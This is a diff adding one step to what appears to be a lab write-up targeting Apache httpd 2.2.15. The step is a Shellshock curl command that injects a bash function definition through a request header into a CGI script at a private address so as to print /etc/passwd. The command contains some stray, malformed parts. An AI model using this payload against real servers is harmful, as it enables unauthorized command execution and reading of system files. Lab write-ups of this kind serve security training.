@@ -81,5 +81,9 @@ Apache httpd 2.2.15 (CentOS)
 
 * show contents of /etc/passwd
 
+`curl -H 'UserAgent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' bash -s :' ' http://10.0.5.23/cgi-bin/status ` 
+
+<img width="938" height="588" alt="image" src="https://github.com/user-attachments/assets/61653c7e-bb7e-4c83-91bd-1ffca98f41ff" />
+
 
 ## Part 5
